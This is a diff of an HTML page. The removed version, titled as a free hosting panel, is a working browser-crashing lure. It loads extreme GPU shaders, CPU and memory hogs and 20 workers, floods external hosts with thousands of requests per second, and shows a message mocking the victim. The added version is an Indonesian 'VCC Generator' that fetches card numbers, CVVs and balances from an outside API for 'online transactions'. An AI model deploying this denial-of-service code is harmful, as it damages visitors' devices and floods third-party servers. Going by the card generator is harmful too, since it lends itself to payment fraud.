@@ -1,439 +1,414 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="id">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no" />
-  <title>FREE PANEL PTEORODACTYL </title>
-  <style>
-    html, body {
-      margin: 0; padding: 0; overflow: hidden;
-      background: #000;
-      height: 100%; width: 100%;
-    }
-    canvas {
-      display: block;
-      width: 100vw; height: 100vh;
-    }
-    #timer {
-      position: absolute;
-      top: 10px;
-      right: 20px;
-      color: red;
-      font-size: 1.5em;
-      font-family: monospace;
-      z-index: 1000;
-    }
-    #status {
-      position: absolute;
-      top: 10px;
-      left: 20px;
-      color: #ff4444;
-      font-family: monospace;
-      font-size: 14px;
-      z-index: 1000;
-    }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VCC Generator</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a2a6c, #b21f1f, #fdbb2d);
+            color: #333;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background-color: rgba(255, 255, 255, 0.95);
+            border-radius: 15px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            padding: 30px;
+            margin-top: 20px;
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        h1 {
+            color: #1a2a6c;
+            margin-bottom: 10px;
+            font-size: 2.2rem;
+        }
+        
+        .subtitle {
+            color: #666;
+            font-size: 1.1rem;
+        }
+        
+        .form-container {
+            background-color: #f8f9fa;
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 30px;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.05);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #444;
+        }
+        
+        select, button {
+            width: 100%;
+            padding: 12px 15px;
+            border-radius: 8px;
+            border: 1px solid #ddd;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        select {
+            background-color: white;
+            cursor: pointer;
+        }
+        
+        select:focus {
+            outline: none;
+            border-color: #1a2a6c;
+            box-shadow: 0 0 0 2px rgba(26, 42, 108, 0.2);
+        }
+        
+        button {
+            background: linear-gradient(to right, #1a2a6c, #2a3a9c);
+            color: white;
+            border: none;
+            cursor: pointer;
+            font-weight: 600;
+            letter-spacing: 0.5px;
+        }
+        
+        button:hover {
+            background: linear-gradient(to right, #2a3a9c, #3a4aac);
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+        
+        button:active {
+            transform: translateY(0);
+        }
+        
+        button:disabled {
+            background: #cccccc;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .loading {
+            text-align: center;
+            margin: 20px 0;
+        }
+        
+        .spinner {
+            border: 4px solid rgba(0, 0, 0, 0.1);
+            border-left-color: #1a2a6c;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .result-container {
+            display: none;
+            margin-top: 30px;
+        }
+        
+        .result-title {
+            text-align: center;
+            margin-bottom: 20px;
+            color: #1a2a6c;
+            font-size: 1.5rem;
+        }
+        
+        .cards-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(250px, 1fr));
+            gap: 20px;
+        }
+        
+        .card {
+            background: linear-gradient(135deg, #1a2a6c, #2a3a9c);
+            color: white;
+            border-radius: 12px;
+            padding: 20px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .card::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            right: -50%;
+            width: 200%;
+            height: 200%;
+            background: rgba(255, 255, 255, 0.1);
+            transform: rotate(30deg);
+        }
+        
+        .card-type {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            background: rgba(255, 255, 255, 0.2);
+            padding: 5px 10px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: 600;
+        }
+        
+        .card-number {
+            font-size: 1.2rem;
+            letter-spacing: 2px;
+            margin: 30px 0 20px;
+            font-family: 'Courier New', monospace;
+        }
+        
+        .card-details {
+            display: flex;
+            justify-content: space-between;
+            font-size: 0.9rem;
+        }
+        
+        .card-detail {
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .card-label {
+            font-size: 0.7rem;
+            opacity: 0.8;
+            margin-bottom: 5px;
+        }
+        
+        .card-value {
+            font-weight: 600;
+        }
+        
+        .error-message {
+            background-color: #ffebee;
+            color: #c62828;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+            text-align: center;
+            display: none;
+        }
+        
+        .success-message {
+            background-color: #e8f5e9;
+            color: #2e7d32;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+            text-align: center;
+            display: none;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 0.9rem;
+        }
+        
+        @media (max-width: 600px) {
+            .container {
+                padding: 20px;
+            }
+            
+            h1 {
+                font-size: 1.8rem;
+            }
+            
+            .cards-container {
+                grid-template-columns: 1fr;
+            }
+        }
+    </style>
 </head>
 <body>
-<canvas id="glcanvas"></canvas>
-<div id="status">WKWKWKWK MATOT YA HPNYA?</div>
-<div id="timer">⏳ 30:00</div>
-
-<script>
-  // ==================== WEBGL EXTREME STRESS ====================
-  const canvas = document.getElementById('glcanvas');
-  canvas.width = window.screen.width * 4; // 4K ULTRA
-  canvas.height = window.screen.height * 4;
-
-  const gl = canvas.getContext('webgl2') || canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-  if (!gl) alert('WebGL not supported');
-
-  const vertexShaderSource = `
-    attribute vec3 position;
-    void main() {
-      gl_Position = vec4(position, 1.0);
-    }
-  `;
-
-  const fragmentShaderSource = `
-    precision highp float;
-    uniform float time;
-    uniform vec2 resolution;
-    uniform int frame;
-
-    #define ITERATIONS 300
-    #define RAY_STEPS 500
-    #define PI 3.14159265359
-
-    mat2 rot(float a) {
-      float c = cos(a), s = sin(a);
-      return mat2(c, -s, s, c);
-    }
-
-    float hash(vec2 p) {
-      p = fract(p * vec2(123.34, 456.21));
-      p += dot(p, p + 45.32);
-      return fract(p.x * p.y);
-    }
-
-    float noise(vec2 p) {
-      vec2 i = floor(p);
-      vec2 f = fract(p);
-      f = f * f * (3.0 - 2.0 * f);
-      return mix(mix(hash(i), hash(i + vec2(1.0, 0.0)), f.x),
-                 mix(hash(i + vec2(0.0, 1.0)), hash(i + vec2(1.0, 1.0)), f.x), f.y);
-    }
-
-    float fbm(vec2 p) {
-      float f = 0.0;
-      float w = 0.5;
-      for (int i = 0; i < 12; i++) {
-        f += w * noise(p);
-        p *= 2.0;
-        w *= 0.5;
-      }
-      return f;
-    }
-
-    float fractal(vec2 uv) {
-      float sum = 0.0;
-      float scale = 1.0;
-      vec2 pos = uv;
-      for (int i = 0; i < 500; i++) {
-        pos = abs(pos) / dot(pos, pos + 0.001) - 1.5;
-        sum += abs(fbm(pos * scale * 2.0));
-        scale *= 1.3;
-      }
-      return sum;
-    }
-
-    float sdSphere(vec3 p, float r) {
-      return length(p) - r;
-    }
-
-    float map(vec3 p) {
-      float d = sdSphere(p, 1.0);
-      for(int i = 0; i < 20; i++) {
-        float fi = float(i);
-        vec3 q = p + 0.8 * vec3(
-          sin(time * 0.7 + fi * 2.0), 
-          cos(time * 0.5 + fi * 1.5), 
-          sin(time * 0.3 + fi)
-        );
-        d = min(d, sdSphere(q, 0.3));
-      }
-      return d;
-    }
-
-    vec3 calcNormal(vec3 p) {
-      vec2 e = vec2(0.001, 0.0);
-      return normalize(vec3(
-        map(p + e.xyy) - map(p - e.xyy),
-        map(p + e.yxy) - map(p - e.yxy),
-        map(p + e.yyx) - map(p - e.yyx)
-      ));
-    }
-
-    float raymarch(vec3 ro, vec3 rd) {
-      float t = 0.0;
-      for(int i = 0; i < RAY_STEPS; i++) {
-        vec3 p = ro + rd * t;
-        float d = map(p);
-        if(d < 0.001 || t > 50.0) break;
-        t += d * 0.8;
-      }
-      return t;
-    }
-
-    vec3 palette(float t) {
-      vec3 a = vec3(0.5, 0.5, 0.5);
-      vec3 b = vec3(0.5, 0.5, 0.5);
-      vec3 c = vec3(1.0, 1.0, 1.0);
-      vec3 d = vec3(0.8, 0.4, 0.2);
-      return a + b * cos(6.28318 * (c * t + d));
-    }
-
-    void main() {
-      vec2 uv = (gl_FragCoord.xy - 0.5 * resolution.xy) / min(resolution.x, resolution.y);
-      uv *= 3.0;
-      
-      // Dynamic camera
-      vec3 ro = vec3(sin(time * 0.3) * 4.0, cos(time * 0.2) * 2.0, 5.0);
-      vec3 rd = normalize(vec3(uv, -1.5));
-      rd.xy *= rot(time * 0.4);
-      rd.xz *= rot(time * 0.3);
-      
-      // Raymarching with multiple samples
-      vec3 col = vec3(0.0);
-      for(int s = 0; s < 4; s++) {
-        float fi = float(s);
-        vec2 jitter = vec2(hash(uv + fi), hash(uv - fi)) * 0.005;
-        vec3 jitteredRd = normalize(vec3(uv + jitter, -1.5));
-        jitteredRd.xy *= rot(time * 0.4 + fi * 0.1);
-        jitteredRd.xz *= rot(time * 0.3 + fi * 0.1);
+    <div class="container">
+        <header>
+            <h1>VCC Generator</h1>
+            <p class="subtitle">Generate Virtual Credit Cards untuk keperluan testing dan transaksi online</p>
+        </header>
         
-        float t = raymarch(ro, jitteredRd);
-        if(t < 50.0) {
-          vec3 p = ro + jitteredRd * t;
-          vec3 normal = calcNormal(p);
-          vec3 light = normalize(vec3(1.0, 2.0, 1.0));
-          float diff = max(dot(normal, light), 0.0);
-          col += palette(length(p) * 0.2 + time * 0.3) * diff;
-        }
-      }
-      col /= 4.0;
-
-      // Fractal background
-      vec2 fuv = uv * rot(time * 0.6);
-      fuv *= 2.0 + sin(time * 2.0) * 1.0;
-      float f = fractal(fuv * 2.0);
-      vec3 fcol = vec3(
-        0.7 + 0.5 * sin(time + f * 20.0),
-        0.5 + 0.7 * cos(time * 1.6 + f * 12.0),
-        f * 1.5
-      );
-
-      // Particle system
-      vec3 partCol = vec3(0.0);
-      for(int i = 0; i < ITERATIONS; i++) {
-        float fi = float(i);
-        vec2 pos = uv * 8.0;
-        pos += vec2(sin(time * 0.8 + fi * 1.2), cos(time * 0.5 + fi * 0.9)) * 3.0;
-        pos *= rot(time * 0.2 + fi * 0.3);
-        float dist = length(pos);
-        float intensity = sin(dist * 25.0 - time * 15.0 + fi) * 0.5 + 0.5;
-        partCol += palette(fi * 0.05 + time * 0.4) * intensity * 0.04 / (dist + 0.3);
-      }
-
-      // Combine everything
-      vec3 finalColor = mix(fcol, col, 0.6) + partCol * 3.0;
-      
-      // Extreme post-processing
-      for(int i = 0; i < 6; i++) {
-        float fi = float(i);
-        finalColor = abs(finalColor - 0.5) * 1.8;
-        finalColor += vec3(
-          sin(finalColor.r * 20.0 + time * 3.0 + fi),
-          cos(finalColor.g * 18.0 + time * 2.5 + fi),
-          sin(finalColor.b * 22.0 + time * 3.5 + fi)
-        ) * 0.1;
-      }
-
-      // Vignette
-      float vignette = 1.0 - length(uv) * 0.4;
-      finalColor *= vignette * vignette;
-
-      gl_FragColor = vec4(finalColor, 1.0);
-    }
-  `;
-
-  function createShader(gl, type, source) {
-    const shader = gl.createShader(type);
-    gl.shaderSource(shader, source);
-    gl.compileShader(shader);
-    if (!gl.getShaderParameter(shader, gl.COMPILE_STATUS)) {
-      alert('Shader compile error: ' + gl.getShaderInfoLog(shader));
-      gl.deleteShader(shader);
-      return null;
-    }
-    return shader;
-  }
-
-  const vertexShader = createShader(gl, gl.VERTEX_SHADER, vertexShaderSource);
-  const fragmentShader = createShader(gl, gl.FRAGMENT_SHADER, fragmentShaderSource);
-
-  const program = gl.createProgram();
-  gl.attachShader(program, vertexShader);
-  gl.attachShader(program, fragmentShader);
-  gl.linkProgram(program);
-  if (!gl.getProgramParameter(program, gl.LINK_STATUS)) {
-    alert('Program link error: ' + gl.getProgramInfoLog(program));
-  }
-  gl.useProgram(program);
-
-  const positionLocation = gl.getAttribLocation(program, 'position');
-  const resolutionLocation = gl.getUniformLocation(program, 'resolution');
-  const timeLocation = gl.getUniformLocation(program, 'time');
-  const frameLocation = gl.getUniformLocation(program, 'frame');
-
-  const positionBuffer = gl.createBuffer();
-  gl.bindBuffer(gl.ARRAY_BUFFER, positionBuffer);
-  const positions = new Float32Array([
-    -1, -1, 0,
-     1, -1, 0,
-    -1,  1, 0,
-     1,  1, 0
-  ]);
-  gl.bufferData(gl.ARRAY_BUFFER, positions, gl.STATIC_DRAW);
-
-  gl.enableVertexAttribArray(positionLocation);
-  gl.vertexAttribPointer(positionLocation, 3, gl.FLOAT, false, 0, 0);
-
-  let frame = 0;
-  function render(time) {
-    time *= 0.001;
-    frame++;
-    
-    gl.viewport(0, 0, canvas.width, canvas.height);
-    gl.uniform2f(resolutionLocation, canvas.width, canvas.height);
-    gl.uniform1f(timeLocation, time);
-    gl.uniform1i(frameLocation, frame);
-    
-    // 8x draw calls for extreme stress
-    for (let i = 0; i < 8; i++) {
-      gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
-    }
-    
-    requestAnimationFrame(render);
-  }
-  requestAnimationFrame(render);
-
-  // ==================== NETWORK FLOOD EXTREME ====================
-  console.log("🌐 STARTING NETWORK FLOOD...");
-  
-  // 1. ULTRA FETCH FLOOD (2000x per second)
-  setInterval(() => {
-    for (let i = 0; i < 2000; i++) {
-      fetch(`https://toko-clariven.vercel.app?ultra=${Math.random()}&frame=${frame}`).catch(()=>{});
-      navigator.sendBeacon(`https://toko-clariven.vercel.app?beacon=${Math.random()}`);
-    }
-  }, 100);
-
-  // 2. MEGA IMAGE FLOOD (1000x per second)
-  setInterval(() => {
-    for (let i = 0; i < 1000; i++) {
-      const img = new Image();
-      img.src = `https://picsum.photos/400/400?rand=${Math.random()}&stress=true`;
-      const img2 = new Image();
-      img2.src = `https://source.unsplash.com/random/800x600?sig=${Math.random()}`;
-    }
-  }, 100);
-
-  // 3. IFRAME NUCLEAR FLOOD (500x per second)
-  setInterval(() => {
-    for (let i = 0; i < 500; i++) {
-      const iframe = document.createElement("iframe");
-      iframe.src = `https://example.com/?nuclear=${Math.random()}`;
-      iframe.style.display = "none";
-      document.body.appendChild(iframe);
-      setTimeout(() => {
-        try { iframe.remove(); } catch(e) {}
-      }, 3000);
-    }
-  }, 100);
-
-  // 4. AUDIO CONTEXT MASSACRE (300x per second)
-  setInterval(() => {
-    for (let i = 0; i < 300; i++) {
-      try {
-        const ctx = new (window.AudioContext || window.webkitAudioContext)();
-        const osc = ctx.createOscillator();
-        const gain = ctx.createGain();
-        gain.gain.value = 0.00001;
-        osc.connect(gain);
-        gain.connect(ctx.destination);
-        osc.start();
-        osc.stop(ctx.currentTime + 0.02);
-      } catch(e) {}
-    }
-  }, 100);
-
-  // ==================== CPU DESTROYER ====================
-  console.log("🔥 ACTIVATING CPU DESTROYER...");
-  
-  // 1. MAIN THREAD NUCLEAR CALCULATIONS
-  setInterval(() => {
-    let total = 0;
-    for (let i = 0; i < 50000000; i++) {
-      total += Math.sqrt(i) * Math.sin(i) * Math.cos(i) * Math.log(i + 1) * Math.tan(i * 0.001);
-    }
-  }, 2000);
-
-  // 2. MEMORY HOG EXTREME
-  const memoryArrays = [];
-  setInterval(() => {
-    for (let i = 0; i < 10; i++) {
-      const hugeArray = new Float64Array(5000000); // 40MB each
-      for (let j = 0; j < hugeArray.length; j++) {
-        hugeArray[j] = Math.sin(j) * Math.cos(j);
-      }
-      memoryArrays.push(hugeArray);
-    }
-  }, 5000);
-
-  // 3. WEB WORKER ARMY (20 workers)
-  if (window.Worker) {
-    const workerCode = `
-      let data = [];
-      setInterval(() => {
-        // CPU stress
-        let sum = 0;
-        for (let i = 0; i < 5000000; i++) {
-          sum += Math.sqrt(i) * Math.sin(i) * Math.cos(i);
-        }
+        <div class="form-container">
+            <div class="form-group">
+                <label for="cardType">Jenis Kartu</label>
+                <select id="cardType">
+                    <option value="Visa">Visa</option>
+                    <option value="Mastercard">Mastercard</option>
+                    <option value="American Express">American Express</option>
+                </select>
+            </div>
+            
+            <div class="form-group">
+                <label for="cardCount">Jumlah Kartu</label>
+                <select id="cardCount">
+                    <option value="1">1 Kartu</option>
+                    <option value="2">2 Kartu</option>
+                    <option value="3" selected>3 Kartu</option>
+                    <option value="5">5 Kartu</option>
+                    <option value="10">10 Kartu</option>
+                </select>
+            </div>
+            
+            <button id="generateBtn">Generate VCC</button>
+        </div>
         
-        // Memory stress
-        const bigArray = new Array(500000);
-        for (let i = 0; i < bigArray.length; i++) {
-          bigArray[i] = {
-            x: Math.random(), y: Math.random(), z: Math.random(),
-            data: new Array(100).fill(Math.random())
-          };
-        }
-        data.push(bigArray);
+        <div class="loading" id="loadingIndicator">
+            <div class="spinner"></div>
+            <p>Sedang mengenerate kartu...</p>
+        </div>
         
-        postMessage({sum: sum, memory: data.length});
-      }, 100);
-    `;
+        <div class="error-message" id="errorMessage">
+            Terjadi kesalahan saat mengambil data. Silakan coba lagi.
+        </div>
+        
+        <div class="success-message" id="successMessage">
+            Kartu berhasil digenerate!
+        </div>
+        
+        <div class="result-container" id="resultContainer">
+            <h2 class="result-title">Virtual Credit Cards</h2>
+            <div class="cards-container" id="cardsContainer">
+                <!-- Kartu akan ditampilkan di sini -->
+            </div>
+        </div>
+    </div>
     
-    const blob = new Blob([workerCode], {type: 'application/javascript'});
-    for (let i = 0; i < 20; i++) {
-      const worker = new Worker(URL.createObjectURL(blob));
-      worker.onmessage = (e) => {
-        // Keeping workers busy
-      };
-    }
-  }
+    <footer>
+        <p>© 2023 VCC Generator | Untuk keperluan testing dan edukasi</p>
+    </footer>
 
-  // ==================== DOM BOMBARDMENT ====================
-  setInterval(() => {
-    for (let i = 0; i < 100; i++) {
-      const div = document.createElement("div");
-      div.innerHTML = "STRESS TEST " + Math.random();
-      div.style.position = "absolute";
-      div.style.left = Math.random() * 100 + "vw";
-      div.style.top = Math.random() * 100 + "vh";
-      div.style.color = "transparent";
-      document.body.appendChild(div);
-      setTimeout(() => div.remove(), 1000);
-    }
-  }, 500);
-
-  // ==================== TIMER & REDIRECT ====================
-  // Auto redirect setelah 30 menit
-  setTimeout(() => {
-    window.location.href = "https://bugurl-hana1305-forevers-projects.vercel.app/";
-  }, 1800000);
-
-  // Timer countdown
-  let duration = 30 * 60;
-  const timerElement = document.getElementById('timer');
-  setInterval(() => {
-    const mins = String(Math.floor(duration / 60)).padStart(2, '0');
-    const secs = String(duration % 60).padStart(2, '0');
-    timerElement.textContent = `⏳ ${mins}:${secs}`;
-    duration--;
-  }, 1000);
-
-  // ==================== LOGGING ====================
-  setInterval(() => {
-    console.log("💀 NUCLEAR COMBO ACTIVE - SYSTEM STRESS: MAXIMUM");
-    console.log("🔥 GPU: 100% | CPU: 100% | RAM: FLOODED | NETWORK: SATURATED");
-  }, 3000);
-
-  console.log("🚀 SUPER COMBO STRESS TEST ACTIVATED!");
-  console.log("💀 EXPECT SYSTEM INSTABILITY WITHIN MINUTES!");
-
-</script>
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const generateBtn = document.getElementById('generateBtn');
+            const cardType = document.getElementById('cardType');
+            const cardCount = document.getElementById('cardCount');
+            const loadingIndicator = document.getElementById('loadingIndicator');
+            const errorMessage = document.getElementById('errorMessage');
+            const successMessage = document.getElementById('successMessage');
+            const resultContainer = document.getElementById('resultContainer');
+            const cardsContainer = document.getElementById('cardsContainer');
+            
+            // Sembunyikan elemen yang tidak perlu di awal
+            loadingIndicator.style.display = 'none';
+            errorMessage.style.display = 'none';
+            successMessage.style.display = 'none';
+            resultContainer.style.display = 'none';
+            
+            generateBtn.addEventListener('click', function() {
+                // Tampilkan loading indicator
+                loadingIndicator.style.display = 'block';
+                errorMessage.style.display = 'none';
+                successMessage.style.display = 'none';
+                resultContainer.style.display = 'none';
+                generateBtn.disabled = true;
+                
+                // Ambil nilai dari form
+                const type = cardType.value;
+                const count = cardCount.value;
+                
+                // Buat URL API
+                const apiUrl = `https://api.siputzx.my.id/api/tools/vcc-generator?type=${type}&count=${count}`;
+                
+                // Panggil API
+                fetch(apiUrl)
+                    .then(response => {
+                        if (!response.ok) {
+                            throw new Error('Network response was not ok');
+                        }
+                        return response.json();
+                    })
+                    .then(data => {
+                        // Sembunyikan loading indicator
+                        loadingIndicator.style.display = 'none';
+                        generateBtn.disabled = false;
+                        
+                        // Periksa apakah data berhasil diterima
+                        if (data && data.status === 'success' && data.data && data.data.length > 0) {
+                            // Tampilkan kartu
+                            displayCards(data.data);
+                            successMessage.style.display = 'block';
+                            resultContainer.style.display = 'block';
+                        } else {
+                            throw new Error('Invalid data received');
+                        }
+                    })
+                    .catch(error => {
+                        console.error('Error:', error);
+                        loadingIndicator.style.display = 'none';
+                        errorMessage.style.display = 'block';
+                        generateBtn.disabled = false;
+                    });
+            });
+            
+            function displayCards(cards) {
+                // Kosongkan container kartu
+                cardsContainer.innerHTML = '';
+                
+                // Loop melalui setiap kartu dan buat elemen HTML-nya
+                cards.forEach(card => {
+                    const cardElement = document.createElement('div');
+                    cardElement.className = 'card';
+                    
+                    // Format nomor kartu dengan spasi setiap 4 digit
+                    const formattedNumber = card.number.replace(/(.{4})/g, '$1 ').trim();
+                    
+                    cardElement.innerHTML = `
+                        <div class="card-type">${card.type || cardType.value}</div>
+                        <div class="card-number">${formattedNumber}</div>
+                        <div class="card-details">
+                            <div class="card-detail">
+                                <span class="card-label">Pemegang Kartu</span>
+                                <span class="card-value">${card.holder || 'N/A'}</span>
+                            </div>
+                            <div class="card-detail">
+                                <span class="card-label">Expires</span>
+                                <span class="card-value">${card.expiry || 'N/A'}</span>
+                            </div>
+                        </div>
+                        <div class="card-details" style="margin-top: 10px;">
+                            <div class="card-detail">
+                                <span class="card-label">CVV</span>
+                                <span class="card-value">${card.cvv || 'N/A'}</span>
+                            </div>
+                            <div class="card-detail">
+                                <span class="card-label">Balance</span>
+                                <span class="card-value">${card.balance || 'N/A'}</span>
+                            </div>
+                        </div>
+                    `;
+                    
+                    cardsContainer.appendChild(cardElement);
+                });
+            }
+        });
+    </script>
 </body>
 </html>
